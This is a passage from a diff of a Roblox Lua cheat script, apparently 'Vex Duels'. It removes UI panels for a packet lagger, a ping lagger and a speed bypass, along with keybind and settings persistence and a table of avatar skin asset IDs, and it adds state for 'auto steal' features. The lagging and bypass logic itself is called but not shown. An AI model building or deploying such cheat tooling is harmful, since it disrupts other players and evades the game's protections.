-        elseif not hasBrainrot and plLastBrainrot then
-            plBrainrotMode, plLastBrainrot, plManualOverride = false, false, false
-            _G._VexDuelsPingLaggerFlip(false, false)
-        end
-    end))
-
-    local PANEL_W = isSmall and 190 or 232
-    local ROW_H   = 34
-    local pnlRefresh = {}
-    local pnlHomes   = {}
-    local panelList  = {}
-
-    local function corner(o, r) local c = Instance.new("UICorner", o); c.CornerRadius = UDim.new(0, r); return c end
-    local function stroke(o, col, th, tr)
-        local s = Instance.new("UIStroke", o)
-        s.ApplyStrokeMode = Enum.ApplyStrokeMode.Border
-        s.Color = col; s.Thickness = th or 1; s.Transparency = tr or 0.4
-        return s
-    end
-    local function glow(o, pad)
-        local g = Instance.new("ImageLabel", o)
-        g.Name = "Glow"
-        g.BackgroundTransparency = 1
-        g.Image = "rbxassetid://5028857084"
-        g.ImageColor3 = accent()
-        g.ImageTransparency = 0.82
-        g.ScaleType = Enum.ScaleType.Slice
-        g.SliceCenter = Rect.new(24, 24, 276, 276)
-        g.Size = UDim2.new(1, (pad or 12) * 2, 1, (pad or 12) * 2)
-        g.Position = UDim2.new(0, -(pad or 12), 0, -(pad or 12))
-        g.ZIndex = 55
-        return g
-    end
-
-    local function pnlClick(btn)
-    pcall(function()
-        Vex.playSfx("mclick")
-        local sc = btn:FindFirstChildWhichIsA("UIScale")
-        if not sc then sc = Instance.new("UIScale", btn) end
-        sc.Scale = 0.95
-        TweenService:Create(sc, TweenInfo.new(0.22, Enum.EasingStyle.Back, Enum.EasingDirection.Out), { Scale = 1 }):Play()
-    end)
-end
-local function pnlHover(btn)
-    pcall(function()
-        btn.MouseEnter:Connect(function()
-            TweenService:Create(btn, TweenInfo.new(0.15), { BackgroundTransparency = math.max((btn.BackgroundTransparency or 0) - 0.12, 0) }):Play()
-        end)
-    end)
-end
-
-local function pnlDrag(frame, handle, key)
-        local held, from, start, ref
-        pnlHomes[key] = { frame = frame, home = frame.Position }
-        local saved = _G._VexDuelsPanelPos and _G._VexDuelsPanelPos[key]
-        if type(saved) == "table" and #saved == 4 then
-            frame.Position = UDim2.new(saved[1], saved[2], saved[3], saved[4])
-        end
-        handle.InputBegan:Connect(function(p)
-            local t = p.UserInputType
-            if t == Enum.UserInputType.MouseButton1 or t == Enum.UserInputType.Touch then
-                held, from, start, ref = true, p.Position, frame.Position, p
-            end
-        end)
-        UIS.InputChanged:Connect(function(p)
-            if not held then return end
-            if p.UserInputType == Enum.UserInputType.MouseMovement or p == ref then
-                local dl = p.Position - from
-                frame.Position = UDim2.new(start.X.Scale, start.X.Offset + dl.X, start.Y.Scale, start.Y.Offset + dl.Y)
-            end
-        end)
-        UIS.InputEnded:Connect(function(p)
-            if held and (p == ref or p.UserInputType == Enum.UserInputType.MouseButton1 or p.UserInputType == Enum.UserInputType.Touch) then
-                held, ref = false, nil
-                local la = frame.Position
-                _G._VexDuelsPanelPos = _G._VexDuelsPanelPos or {}
-                _G._VexDuelsPanelPos[key] = { la.X.Scale, la.X.Offset, la.Y.Scale, la.Y.Offset }
-                if _G.KRIXSaveNow then pcall(_G.KRIXSaveNow) end
-            end
-        end)
-    end
-
-    local function newPanel(key, titleText, anchorX, anchorY, onClose)
-        local gui = Instance.new("ScreenGui")
-        gui.Name = "VexDuelsPanel_" .. key
-        gui.ResetOnSpawn = false
-        gui.IgnoreGuiInset = true
-        gui.Enabled = false
-        if _G._VexDuelsMountOnTop then _G._VexDuelsMountOnTop(gui, 999998) else gui.Parent = LP:WaitForChild("PlayerGui") end
-
-        local card = Instance.new("Frame", gui)
-        card.Name = "Panel"
-        card.AnchorPoint = Vector2.new(0.5, 0.5)
-        card.Position = UDim2.new(0.5, anchorX, 0.5, anchorY or 0)
-        card.Size = UDim2.fromOffset(PANEL_W, 60)
-        card.BackgroundColor3 = C_CARD
-        card.BorderSizePixel = 0
-        card.AutomaticSize = Enum.AutomaticSize.Y
-        card.ZIndex = 60
-        corner(card, 12)
-        local cardStroke = stroke(card, C_LINE, 1, 0.35)
-        local pad = Instance.new("UIPadding", card)
-        pad.PaddingTop = UDim.new(0, 12); pad.PaddingBottom = UDim.new(0, 12)
-        pad.PaddingLeft = UDim.new(0, 12); pad.PaddingRight = UDim.new(0, 12)
-        local list = Instance.new("UIListLayout", card)
-        list.Padding = UDim.new(0, 8); list.SortOrder = Enum.SortOrder.LayoutOrder
-
-        local bar = Instance.new("Frame", card)
-        bar.Name = "TitleBar"; bar.BackgroundTransparency = 1
-        bar.Size = UDim2.new(1, 0, 0, 22); bar.LayoutOrder = 0; bar.ZIndex = 61
-        local dragBtn = Instance.new("TextButton", bar)
-        dragBtn.BackgroundTransparency = 1; dragBtn.Text = ""; dragBtn.AutoButtonColor = false
-        dragBtn.Size = UDim2.fromScale(1, 1); dragBtn.ZIndex = 61
-        pnlDrag(card, dragBtn, key)
-        local title = Instance.new("TextLabel", bar)
-        title.BackgroundTransparency = 1
-        title.Size = UDim2.new(1, 0, 1, 0)
-        title.Text = titleText
-        title.TextColor3 = C_TXT
-        title.Font = Enum.Font.GothamBlack
-        title.TextSize = 14
-        title.TextXAlignment = Enum.TextXAlignment.Center
-        title.ZIndex = 62
-
-        local body
-        local collapse = Instance.new("TextButton", bar)
-        collapse.Name = "Collapse"; collapse.AnchorPoint = Vector2.new(0, 0.5)
-        collapse.Position = UDim2.new(0, 0, 0.5, 0)
-        collapse.Size = UDim2.fromOffset(20, 20)
-        collapse.BackgroundColor3 = C_KEY; collapse.BorderSizePixel = 0; collapse.AutoButtonColor = false
-        collapse.Text = "\u{2212}"; collapse.TextColor3 = accent()
-        collapse.Font = Enum.Font.GothamBlack; collapse.TextSize = 15; collapse.ZIndex = 63
-        corner(collapse, 6)
-        local closeBtn = Instance.new("TextButton", bar)
-        closeBtn.Name = "Close"; closeBtn.AnchorPoint = Vector2.new(1, 0.5)
-        closeBtn.Position = UDim2.new(1, 0, 0.5, 0)
-        closeBtn.Size = UDim2.fromOffset(20, 20)
-        closeBtn.BackgroundColor3 = C_KEY; closeBtn.BorderSizePixel = 0; closeBtn.AutoButtonColor = false
-        closeBtn.Text = "X"; closeBtn.TextColor3 = C_TXT
-        closeBtn.Font = Enum.Font.GothamBold; closeBtn.TextSize = 11; closeBtn.ZIndex = 63
-        corner(closeBtn, 6)
-
-        body = Instance.new("Frame", card)
-        body.Name = "Body"; body.BackgroundTransparency = 1
-        body.Size = UDim2.new(1, 0, 0, 0); body.AutomaticSize = Enum.AutomaticSize.Y
-        body.LayoutOrder = 2; body.ZIndex = 60
-        local bodyList = Instance.new("UIListLayout", body)
-        bodyList.Padding = UDim.new(0, 8); bodyList.SortOrder = Enum.SortOrder.LayoutOrder
-        Instance.new("UIPadding", body).PaddingTop = UDim.new(0, 8)
-
-        local collapsed = false
-        collapse.MouseButton1Click:Connect(function()
-            collapsed = not collapsed
-            body.Visible = not collapsed
-            collapse.Text = collapsed and "+" or "\u{2212}"
-        end)
-        closeBtn.MouseButton1Click:Connect(function()
-            gui.Enabled = false
-            _G._VexDuelsPanelOpen[key] = false
-            if onClose then pcall(onClose) end
-            if _G._VexDuelsSyncPanelBtn then pcall(_G._VexDuelsSyncPanelBtn, key) end
-            if _G._VexDuelsRefreshPanelBtns then pcall(_G._VexDuelsRefreshPanelBtns) end
-            if _G.KRIXSaveNow then pcall(_G.KRIXSaveNow) end
-        end)
-
-        local lit = false
-        local function setLit(on)
-            lit = on == true
-            cardStroke.Color = lit and accent() or C_LINE
-            cardStroke.Transparency = lit and 0.1 or 0.35
-            cardStroke.Thickness = lit and 1.6 or 1
-        end
-
-        table.insert(pnlRefresh, function()
-            collapse.TextColor3 = accent()
-            local g = card:FindFirstChild("Glow"); if g then g.ImageColor3 = accent() end
-            setLit(lit)
-        end)
-
-        return gui, body, card, setLit
-    end
-
-    local function addPower(card, order, onFlip, setLit)
-        local btn = Instance.new("TextButton", card)
-        btn.Name = "PowerButton"
-        btn.Size = UDim2.new(1, 0, 0, 34); btn.LayoutOrder = order
-        btn.BackgroundColor3 = C_CTRL; btn.BorderSizePixel = 0; btn.AutoButtonColor = false
-        btn.Text = "Enable"; btn.TextColor3 = C_DIM
-        btn.Font = Enum.Font.GothamBold; btn.TextSize = 14; btn.ZIndex = 61
-        corner(btn, 9)
-        local bStroke = stroke(btn, C_LINE, 1, 0.5)
-        local api = {}
-        function api.SetVisual(on)
-            btn.Text = on and "Disable" or "Enable"
-            TweenService:Create(btn, TweenInfo.new(0.14), {
-                BackgroundColor3 = on and accent() or C_CTRL,
-                TextColor3 = on and Color3.fromRGB(0, 0, 0) or C_DIM,
-            }):Play()
-            bStroke.Color = on and accent() or C_LINE
-            bStroke.Transparency = on and 0.1 or 0.5
-            if setLit then setLit(on) end
-        end
-        btn.MouseButton1Click:Connect(onFlip)
-        table.insert(pnlRefresh, function() if api.Refresh then api.Refresh() end end)
-        return api, btn
-    end
-
-    local function addRow(parent, order, labelText, chipW)
-        local row = Instance.new("Frame", parent)
-        row.Name = labelText; row.Size = UDim2.new(1, 0, 0, ROW_H); row.LayoutOrder = order
-        row.BackgroundColor3 = C_KEY; row.BorderSizePixel = 0; row.ZIndex = 61
-        corner(row, 8)
-        local rowStroke = stroke(row, C_LINE, 1, 0.55)
-        local label = Instance.new("TextLabel", row)
-        label.BackgroundTransparency = 1; label.Position = UDim2.fromOffset(10, 0)
-        label.Size = UDim2.new(1, -(chipW + 20), 1, 0)
-        label.Text = labelText; label.TextColor3 = C_TXT
-        label.Font = Enum.Font.GothamMedium; label.TextSize = 12
-        label.TextXAlignment = Enum.TextXAlignment.Left; label.ZIndex = 62
-        table.insert(pnlRefresh, function() rowStroke.Color = C_LINE end)
-        return row
-    end
-
-    local function addChip(row, chipW, text, editable)
-        local chip
-        if editable then
-            chip = Instance.new("TextBox", row); chip.ClearTextOnFocus = false
-        else
-            chip = Instance.new("TextButton", row); chip.AutoButtonColor = false
-        end
-        chip.Name = "Chip"; chip.AnchorPoint = Vector2.new(1, 0.5)
-        chip.Position = UDim2.new(1, -8, 0.5, 0)
-        chip.Size = UDim2.fromOffset(chipW, 22)
-        chip.BackgroundColor3 = accent(); chip.BorderSizePixel = 0
-        chip.Text = text; chip.TextColor3 = Color3.fromRGB(0, 0, 0)
-        chip.Font = Enum.Font.GothamBold; chip.TextSize = 11; chip.ZIndex = 63
-        chip.TextScaled = true; chip.ClipsDescendants = true
-        do local c = Instance.new("UITextSizeConstraint", chip); c.MaxTextSize = 11; c.MinTextSize = 6 end
-        corner(chip, 7)
-        table.insert(pnlRefresh, function() chip.BackgroundColor3 = accent() end)
-        return chip
-    end
-
-    local function panelTag(st)
-        if st == _G._VexDuelsDuelLagger  then return "panel:duelLagger"
-        elseif st == _G._VexDuelsPingLagger  then return "panel:pingLagger"
-        elseif st == _G._VexDuelsSpeedBypass then return "panel:speedBypass" end
-        return nil
-    end
-    local panelKeyDraws = {}
-
-    local function bindKey(chip, state, onPress)
-        local function draw()
-            local kc = state.key and Enum.KeyCode[state.key]
-            chip.Text = kc and _G._VexDuelsKeyName(kc) or "None"
-        end
-        draw()
-        panelKeyDraws[#panelKeyDraws + 1] = draw
-        chip.MouseButton1Click:Connect(function()
-            chip.Text = "..."
-            if _G._VexDuelsBeginKeyCapture then _G._VexDuelsBeginKeyCapture() end
-            local conn; conn = UIS.InputBegan:Connect(function(i, g)
-                if not (i.UserInputType == Enum.UserInputType.Keyboard or isGamepad(i)) then return end
-                local kc = i.KeyCode
-                if kc == Enum.KeyCode.Escape then
-                    draw(); if _G._VexDuelsEndKeyCapture then _G._VexDuelsEndKeyCapture() end; conn:Disconnect(); return
-                end
-                if kc == Enum.KeyCode.Backspace then
-                    state.key = nil; draw()
-                    if _G._VexDuelsEndKeyCapture then _G._VexDuelsEndKeyCapture() end
-                    conn:Disconnect()
-                    if _G.KRIXSaveNow then pcall(_G.KRIXSaveNow) end
-                    return
-                end
-                if kc == Enum.KeyCode.Unknown then return end
-                state.key = kc.Name
-                if _G._AdaptKeybindSteal then pcall(_G._AdaptKeybindSteal, kc, panelTag(state)) end
-                draw()
-                if _G._VexDuelsEndKeyCapture then _G._VexDuelsEndKeyCapture() end
-                conn:Disconnect()
-                if _G.KRIXSaveNow then pcall(_G.KRIXSaveNow) end
-            end)
-        end)
-        panelList[#panelList + 1] = { state = state, onPress = onPress }
-        return draw
-    end
-
-    _G._VexDuelsRefreshAllPanelKeys = function()
-        for _, d in ipairs(panelKeyDraws) do pcall(d) end
-    end
-
-    do
-        local st = _G._VexDuelsDuelLagger
-        local gui, body, card, setLit = newPanel("duelLagger", "Vex Packet Lagger", -270, 0, function()
-            st.enabled = false
-        end)
-
-        local power, drawKey
-        local function flip(force)
-            local want = force
-            if want == nil then want = not st.enabled end
-            if want and not gui.Enabled then want = false end
-            st.enabled = want
-            power.SetVisual(st.enabled)
-            pcall(_G._VexDuelsDuelLaggerApply, st.enabled)
-            if _G.KRIXSaveNow then pcall(_G.KRIXSaveNow) end
-        end
-
-        local modeRow = Instance.new("Frame", body)
-        modeRow.Name = "Modes"; modeRow.LayoutOrder = 1
-        modeRow.BackgroundTransparency = 1
-        modeRow.Size = UDim2.new(1, 0, 0, 30)
-        local ml = Instance.new("UIListLayout", modeRow)
-        ml.FillDirection = Enum.FillDirection.Horizontal
-        ml.SortOrder = Enum.SortOrder.LayoutOrder
-        ml.VerticalAlignment = Enum.VerticalAlignment.Center
-        ml.Padding = UDim.new(0, 5)
-        local modeBtns = {}
-        local function refreshModes()
-            for _, m in ipairs(DL_MODES) do
-                local b = modeBtns[m]
-                if b then
-                    local on = (m == st.mode)
-                    b.BackgroundColor3 = on and accent() or C_KEY
-                    b.TextColor3 = on and Color3.fromRGB(0, 0, 0) or C_DIM
-                end
-            end
-        end
-        for i, m in ipairs(DL_MODES) do
-            local b = Instance.new("TextButton", modeRow)
-            b.LayoutOrder = i
-            b.Size = UDim2.new(0.25, -4, 1, 0)
-            b.BackgroundColor3 = C_KEY; b.BorderSizePixel = 0; b.AutoButtonColor = false
-            b.Text = m; b.TextColor3 = C_DIM
-            b.Font = Enum.Font.GothamBold; b.TextSize = 11; b.ZIndex = 62
-            corner(b, 8); stroke(b, C_LINE, 1, 0.6)
-            modeBtns[m] = b
-            b.MouseEnter:Connect(function()
-                if st.mode ~= m then b.BackgroundColor3 = C_CTRL; b.TextColor3 = C_TXT end
-            end)
-            b.MouseLeave:Connect(function()
-                if st.mode ~= m then b.BackgroundColor3 = C_KEY; b.TextColor3 = C_DIM end
-            end)
-            b.MouseButton1Click:Connect(function()
-                if st.mode == m then return end
-                st.mode = m
-                refreshModes()
-                if _G.KRIXSaveNow then pcall(_G.KRIXSaveNow) end
-            end)
-        end
-        table.insert(pnlRefresh, refreshModes)
-
-        power = addPower(card, 1, function() flip() end, setLit)
-
-        local keyRow = addRow(body, 3, "Keybind", 62)
-        local keyChip = addChip(keyRow, 62, "None", false)
-        drawKey = bindKey(keyChip, st, function() flip() end)
-
-        power.Refresh = function() power.SetVisual(st.enabled) end
-        power.SetVisual(st.enabled)
-        refreshModes()
-
-        _G._VexDuelsShowDuelLagger = function(on)
-            gui.Enabled = on == true
-            if not gui.Enabled then flip(false) end
-        end
-        _G._VexDuelsDuelLaggerRefresh = function()
-            drawKey(); refreshModes(); power.SetVisual(st.enabled)
-        end
-    end
-
-    do
-        local st = _G._VexDuelsPingLagger
-        local gui, body, card, setLit = newPanel("pingLagger", "Ping Lagger", 0, 0, function()
-            st.enabled = false
-        end)
-        local power, drawKey
-        local function flip(force)
-            local want = force
-            if want == nil then want = not st.enabled end
-            if want and not gui.Enabled then want = false end
-            pcall(_G._VexDuelsPingLaggerFlip, want, true)
-            power.SetVisual(st.enabled)
-            if _G.KRIXSaveNow then pcall(_G.KRIXSaveNow) end
-        end
-        power = addPower(card, 1, function() flip() end, setLit)
-        local powRow = addRow(body, 1, "Power", 72)
-        local powChip = addChip(powRow, 72, tostring(st.speed), true)
-        powChip.FocusLost:Connect(function()
-            local n = tonumber(powChip.Text)
-            if n then st.speed = math.clamp(math.floor(n), 1000, 500000) end
-            powChip.Text = tostring(st.speed)
-            if _G.KRIXSaveNow then pcall(_G.KRIXSaveNow) end
-        end)
-        local delRow = addRow(body, 2, "Delay", 72)
-        local delChip = addChip(delRow, 72, tostring(st.interval), true)
-        delChip.FocusLost:Connect(function()
-            local n = tonumber(delChip.Text)
-            if n then st.interval = math.clamp(n, 0.01, 1) end
-            delChip.Text = tostring(st.interval)
-            if _G.KRIXSaveNow then pcall(_G.KRIXSaveNow) end
-        end)
-        local autoRow = addRow(body, 3, "Auto Brainrot", 52)
-        local autoChip = addChip(autoRow, 52, st.autoBrainrot and "ON" or "OFF", false)
-        autoChip.MouseButton1Click:Connect(function()
-            st.autoBrainrot = not st.autoBrainrot
-            autoChip.Text = st.autoBrainrot and "ON" or "OFF"
-            if _G.KRIXSaveNow then pcall(_G.KRIXSaveNow) end
-        end)
-        local keyRow = addRow(body, 4, "Keybind", 62)
-        local keyChip = addChip(keyRow, 62, "None", false)
-        drawKey = bindKey(keyChip, st, function() flip() end)
-        power.Refresh = function() power.SetVisual(st.enabled) end
-        power.SetVisual(st.enabled)
-        _G._VexDuelsShowPingLagger = function(on)
-            gui.Enabled = on == true
-            if not gui.Enabled then flip(false) end
-        end
-        _G._VexDuelsPingLaggerRefresh = function()
-            drawKey()
-            powChip.Text = tostring(st.speed)
-            delChip.Text = tostring(st.interval)
-            autoChip.Text = st.autoBrainrot and "ON" or "OFF"
-            power.SetVisual(st.enabled)
-        end
-    end
-
-    do
-        local st = _G._VexDuelsSpeedBypass
-        local gui, body, card, setLit = newPanel("speedBypass", "Speed Bypass", 270, 0, function()
-            st.enabled = false
-        end)
-        local power, drawKey
-        local function flip(force)
-            local want = force
-            if want == nil then want = not st.enabled end
-            if want and not gui.Enabled then want = false end
-            st.enabled = want
-            power.SetVisual(st.enabled)
-            pcall(_G._VexDuelsSpeedBypassApply, st.enabled)
-            if _G.KRIXSaveNow then pcall(_G.KRIXSaveNow) end
-        end
-        power = addPower(card, 1, function() flip() end, setLit)
-        local powRow = addRow(body, 1, "Power", 72)
-        local powChip = addChip(powRow, 72, tostring(st.power), true)
-        powChip.FocusLost:Connect(function()
-            local n = tonumber(powChip.Text)
-            st.power = n and math.clamp(math.floor(n), 10000, 150000) or 100000
-            powChip.Text = tostring(st.power)
-            if st.enabled then
-                pcall(_G._VexDuelsSpeedBypassApply, false)
-                pcall(_G._VexDuelsSpeedBypassApply, true)
-            end
-            if _G.KRIXSaveNow then pcall(_G.KRIXSaveNow) end
-        end)
-        local keyRow = addRow(body, 2, "Keybind", 62)
-        local keyChip = addChip(keyRow, 62, "None", false)
-        drawKey = bindKey(keyChip, st, function() flip() end)
-        power.Refresh = function() power.SetVisual(st.enabled) end
-        power.SetVisual(st.enabled)
-        _G._VexDuelsShowSpeedBypass = function(on)
-            gui.Enabled = on == true
-            flip(false)
-        end
-        _G._VexDuelsSpeedBypassRefresh = function()
-            drawKey(); powChip.Text = tostring(st.power); power.SetVisual(st.enabled)
-        end
-    end
-
-    _G._VexDuelsShowPanel = function(key, on)
-        if on and _G._VexDuelsIntroActive then
-            _G._VexDuelsPanelOpen[key] = true
-            return
-        end
-        if key == "duelLagger"  and _G._VexDuelsShowDuelLagger  then _G._VexDuelsShowDuelLagger(on)
-        elseif key == "pingLagger"  and _G._VexDuelsShowPingLagger  then _G._VexDuelsShowPingLagger(on)
-        elseif key == "speedBypass" and _G._VexDuelsShowSpeedBypass then _G._VexDuelsShowSpeedBypass(on) end
-    end
-
-    _G._VexDuelsRefreshPanels = function()
-        for _, fn in ipairs(pnlRefresh) do pcall(fn) end
-    end
-    _G._VexDuelsResetPanels = function()
-        _G._VexDuelsPanelPos = {}
-        for _, nh in pairs(pnlHomes) do pcall(function() nh.frame.Position = nh.home end) end
-        for _, key in ipairs({ "duelLagger", "pingLagger", "speedBypass" }) do
-            _G._VexDuelsPanelOpen[key] = false
-            pcall(_G._VexDuelsShowPanel, key, false)
-        end
-        if _G._VexDuelsRefreshPanelBtns then pcall(_G._VexDuelsRefreshPanelBtns) end
-    end
-
-    _G._VexDuelsRevealPanels = function()
-        local queue = {
-            { "duelLagger", _G._VexDuelsPanelOpen.duelLagger == true },
-            { "pingLagger", _G._VexDuelsPanelOpen.pingLagger == true },
-            { "speedBypass", _G._VexDuelsPanelOpen.speedBypass == true },
-        }
-        local step = 0
-        for _, q in ipairs(queue) do
-            if q[2] then
-                task.delay(step * 0.12, function() pcall(_G._VexDuelsShowPanel, q[1], true) end)
-                step = step + 1
-            else
-                pcall(_G._VexDuelsShowPanel, q[1], false)
-            end
-        end
-        if _G._VexDuelsRefreshPanels then pcall(_G._VexDuelsRefreshPanels) end
-        if _G._VexDuelsRefreshPanelBtns then pcall(_G._VexDuelsRefreshPanelBtns) end
-    end
-
-    UIS.InputBegan:Connect(function(input, gpe)
-        if gpe then return end
-        if _G._VexDuelsKeyCaptureActive and _G._VexDuelsKeyCaptureActive() then return end
-        if not (input.UserInputType == Enum.UserInputType.Keyboard or isGamepad(input)) then return end
-        local name = input.KeyCode.Name
-        for _, p in ipairs(panelList) do
-            if p.state.key and p.state.key == name then pcall(p.onPress) end
-        end
-    end)
-
-    _G._VexDuelsCollectPanels = function()
-        local dl, sb, pl = _G._VexDuelsDuelLagger, _G._VexDuelsSpeedBypass, _G._VexDuelsPingLagger
-        return {
-            open = {
-                duelLagger  = _G._VexDuelsPanelOpen.duelLagger == true,
-                pingLagger  = _G._VexDuelsPanelOpen.pingLagger == true,
-                speedBypass = _G._VexDuelsPanelOpen.speedBypass == true,
-            },
-            pos = _G._VexDuelsPanelPos,
-            keys = { duelLagger = dl.key, speedBypass = sb.key, pingLagger = pl.key },
-            bypassPower = sb.power,
-            pingSpeed = pl.speed, pingDelay = pl.interval, pingAuto = pl.autoBrainrot == true,
-            duelMode = dl.mode, duelScale = dl.scale,
-            duelMini = dl.minimized == true, duelLocked = dl.locked == true,
-        }
-    end
-    _G._VexDuelsRestorePanels = function(saved)
-        if type(saved) ~= "table" then return end
-        if type(saved.pos) == "table" then
-            _G._VexDuelsPanelPos = saved.pos
-            for key, nh in pairs(pnlHomes) do
-                local p = saved.pos[key]
-                if nh.frame and type(p) == "table" and #p == 4 then
-                    nh.frame.Position = UDim2.new(p[1], p[2], p[3], p[4])
-                end
-            end
-        end
-        if type(saved.open) == "table" then
-            for k, v in pairs(saved.open) do _G._VexDuelsPanelOpen[k] = v == true end
-        end
-        local dl, sb, pl = _G._VexDuelsDuelLagger, _G._VexDuelsSpeedBypass, _G._VexDuelsPingLagger
-        if type(saved.keys) == "table" then
-            dl.key, sb.key, pl.key = saved.keys.duelLagger, saved.keys.speedBypass, saved.keys.pingLagger
-        end
-        do
-            local m = saved.duelMode
-            if m == "LOW" or m == "MID" or m == "HIGH" or m == "ULTRA" then dl.mode = m end
-            if tonumber(saved.duelScale) then dl.scale = math.clamp(tonumber(saved.duelScale), 0.7, 1.5) end
-            dl.minimized = saved.duelMini == true
-            dl.locked = saved.duelLocked == true
-        end
-        if tonumber(saved.bypassPower) then sb.power = math.clamp(math.floor(saved.bypassPower), 10000, 150000) end
-        if tonumber(saved.pingSpeed) then pl.speed = math.clamp(math.floor(saved.pingSpeed), 1000, 500000) end
-        if tonumber(saved.pingDelay) then pl.interval = math.clamp(saved.pingDelay, 0.01, 1) end
-        pl.autoBrainrot = saved.pingAuto == true
-        if _G._VexDuelsDuelLaggerRefresh then pcall(_G._VexDuelsDuelLaggerRefresh) end
-        if _G._VexDuelsPingLaggerRefresh then pcall(_G._VexDuelsPingLaggerRefresh) end
-        if _G._VexDuelsSpeedBypassRefresh then pcall(_G._VexDuelsSpeedBypassRefresh) end
-        if _G._VexDuelsRevealPanels then pcall(_G._VexDuelsRevealPanels) end
-    end
-end)()
-
-;(function()
-
-    local LP  = LocalPlayer
-    local UIS = UserInputService
-
-    if _G._VexDuelsCosmeticsRuntime and _G._VexDuelsCosmeticsRuntime.Destroy then
-        pcall(_G._VexDuelsCosmeticsRuntime.Destroy)
-    end
-
-    local _conns = {}
-    local function hubConnect(signal, handler)
-        local c = signal:Connect(handler)
-        _conns[#_conns + 1] = c
-        return c
-    end
-local setVlonESkinEnabled, setVlonEBodyType
+local UserInputService = game:GetService("UserInputService")
+local TweenService = game:GetService("TweenService")
+local HttpService = game:GetService("HttpService")
+
+local LP = Players.LocalPlayer
+local PlayerGui = LP:WaitForChild("PlayerGui")
+
+-- Shared state (must match ZENONETOP names used in steal logic)
+autoStealEnabled = false
+selectedStealMode = "Normal"
+autoStealRadius = 60
+autoStealV1PausePercent = 75
+autoStealV2Version = "V1"
+_G.AceStealRadii = _G.AceStealRadii or { Normal = 60, Semi = 9, V3 = 60 }
+_G.AceStealBarProgress = 0
+_G.PulseAutoRadiusEnabled = false
+
+local function saveAceConfig() end
+setAutoStealVisual = nil
+
+-- Minimal StealBar (progress only, no floating bar)
 do
-local VLONE_SKINS = {
-    ["1"] = {
-        displayName = "1",
-        hats = "1744060292,439945661,1125510,1029025",
-        hair = "",
-        headless = true,
-        korblox = "Right",
-        accessories = {
-            1744060292,
-            439945661,
-            1125510,
-            1029025,
-            11748356,
-            8465506143,
-            11444217173,
-        },
-        clothing = {
-            7424637509,
-            7689651773,
-        },
-    
-    },
-    ["2"] = {
-        displayName = "2",
-        hats = "74891470",
-        hair = "16630147,6346833550,6594911228,6594919952,6823338112,7097747842",
-        headless = true,
-        korblox = "Right",
-        accessories = {
-            74891470,
-            16630147,
-            6346833550,
-            6594911228,
-            6594919952,
-            6823338112,
-            7097747842,
-        },
-        clothing = {
-            18423061209,
-            18423154566,
-        },
-    
-    },
-    ["3"] = {
-        displayName = "3",
-        hats = "215718515,439945661",
-        hair = "7183785281",
-        headless = true,
-        korblox = "Right",
-        accessories = {
-            215718515,
-            439945661,
-            7183785281,
-        },
-        clothing = {
-            15998365201,
-            7689651773,
-        },
-    
-    },
-    ["4"] = {
-        displayName = "4",
-        hats = "10159600649,439946249,17798262442,92482095662016",
-        hair = "139101716417676",
-        headless = true,
-        korblox = "Right",
-        accessories = {
-            10159600649,
-            439946249,
-            17798262442,
-            92482095662016,
-            139101716417676,
-            12490213797,
-        },
-        clothing = {
-            18766106994,
-            13925390578,
-        },
-    
-    },
-    ["5"] = {
-        displayName = "5",
-        hats = "553970961,1744060292",
-        hair = "93268856876777",
-        headless = true,
-        korblox = "Right",
-        accessories = {
-            553970961,
-            1744060292,
-            93268856876777,
-        },
-        clothing = {
-            9478068776,
-            6348682339,
-        },
-    
-    },
-    ["6"] = {
-        hats = "74891470,215718515,439945661,1016143686,1744060292,"
-            .. "10159600649,89012651581593,88365652378427",
-        hair = "126447390530523",
-        headless = true,
-        korblox = "Right",
-        accessories = {
-            74891470,
-            215718515,
-            439945661,
-            1016143686,
-            1744060292,
-            10159600649,
-            89012651581593,
-            126447390530523,
-        },
-        clothing = {
-            88032876921227,
-            108259950755140,
-        },
-        displayName = "6",
-    
-    },
-    ["7"] = {
-        hats = "", hair = "111149505826763", headless = false, korblox = "Off",
-        accessories = { 111149505826763 }, clothing = { 9733132546, 101481154733615 },
-        displayName = "7",
-    
-    },
-    ["8"] = {
-        hats = "", hair = "111149505826763", headless = false, korblox = "Off",
-        accessories = { 111149505826763 }, clothing = { 10796276786, 101481154733615 },
-        displayName = "8",
-    
-    },
-    ["9"] = {
-        hats = "", hair = "111149505826763", headless = false, korblox = "Off",
-        accessories = { 111149505826763 }, clothing = { 8844377623, 101481154733615 },
-        displayName = "9",
-    
-    },
-    ["10"] = {
-        hats = "", hair = "111149505826763", headless = false, korblox = "Off",
-        accessories = { 111149505826763 }, clothing = { 16107371158, 101481154733615 },
-        displayName = "10",
-    
-    },
-    ["11"] = {
-        hats = "", hair = "111149505826763", headless = false, korblox = "Off",
-        accessories = { 111149505826763 }, clothing = { 15970848598, 101481154733615 },
-        displayName = "11",
-    
-    },
-    ["12"] = {
-        hats = "", hair = "111149505826763", headless = false, korblox = "Off",
-        accessories = { 111149505826763 }, clothing = { 8844377623, 101481154733615 },
-        displayName = "12",
-    
-    },
-    ["13"] = {
-        hats = "17274218093", hair = "", headless = false, korblox = "Off",
-        accessories = { 111553288808103, 17274218093, 17387240647 },
-        clothing = { 130666125397672, 91321960147976 },
-        displayName = "13",
-    
-    },
-    ["14"] = {
-        hats = "127788745429250", hair = "", headless = false, korblox = "Off",
-        accessories = { 127788745429250, 143803235928952 },
-        clothing = { 77038549270215, 16717004839 },
-        displayName = "14",
-    
-    },
-    ["15"] = {
-        hats = "8261840689", hair = "", headless = true, korblox = "Right",
-        accessories = { 8261840689 }, clothing = { 7884186381, 13063157758 },
-        displayName = "15",
-    
-    },
-    ["16"] = {
-        hats = "91950080535908", hair = "96954292222783", headless = true, korblox = "Right",
-        accessories = { 91950080535908, 96954292222783, 17309352545, 132404403424262 },
-        clothing = { 9683332649, 13063157758 },
-        displayName = "16",
-    
-    },
-    ["17"] = {
-        hats = "10997283529", hair = "", headless = true, korblox = "Off",
-        accessories = {
-            10997283529, 125085889448130,
-            115566893133129, 103980259507115, 109790632200416, 112532740065682, 120301257476322,
-        },
-        clothing = {},
-        displayName = "17",
-    
-    },
-    ["18"] = {
-        hats = "125157548394108", hair = "", headless = false, korblox = "Off",
-        accessories = {
-            125157548394108, 123231522991173, 74827642361405,
-            115566893133129, 103980259507115, 109790632200416, 112532740065682, 120301257476322,
-        },
-        clothing = {},
-        displayName = "18",
-    
-    },
-    ["19"] = {
-        hats = "136644276218918", hair = "", headless = false, korblox = "Off",
-        accessories = {
-            136644276218918, 132022106987543, 131740907052260,
-            115566893133129, 103980259507115, 109790632200416, 112532740065682, 120301257476322,
-        },
-        clothing = {},
